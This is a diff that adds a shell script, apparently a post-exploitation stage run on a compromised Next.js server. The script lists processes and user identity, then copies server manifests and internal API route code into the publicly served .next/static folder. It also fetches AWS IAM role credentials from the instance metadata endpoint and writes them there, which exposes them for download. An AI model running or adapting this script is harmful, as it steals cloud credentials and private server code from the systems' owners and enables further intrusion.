@@ -1,0 +1,21 @@
+cd /app 2>/dev/null || true
+S=.next/static
+echo CMD2-OK
+id
+ps aux 2>/dev/null | head -40
+ls -la "$S" | tail -40
+cp "$S/k9x.txt" "$S/r1" 2>/dev/null
+cp .next/server/app-paths-manifest.json "$S/manifest" 2>/dev/null
+find .next/server/app/api -maxdepth 6 -type f 2>/dev/null > "$S/api_files"
+echo "== api files"; cat "$S/api_files"
+echo "== internal routes bundle"
+for f in $(find .next/server/app/api/internal -type f 2>/dev/null); do echo "=== $f"; head -c 30000 "$f"; echo; done > "$S/internal_routes" 2>&1
+echo "== module routes"
+for f in $(find .next/server/app/api -maxdepth 5 -type f 2>/dev/null | grep -v '/internal/' | head -40); do echo "=== $f"; head -c 20000 "$f"; echo; done > "$S/other_routes" 2>&1
+echo "== awscreds"
+timeout 5 wget -T 4 -qO /tmp/role http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>/dev/null
+ROLE=$(head -1 /tmp/role)
+echo "role=$ROLE"
+if [ -n "$ROLE" ]; then timeout 5 wget -T 4 -qO "$S/awscreds" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE" 2>/dev/null; fi
+ls -la "$S"
+echo CMD2-DONE
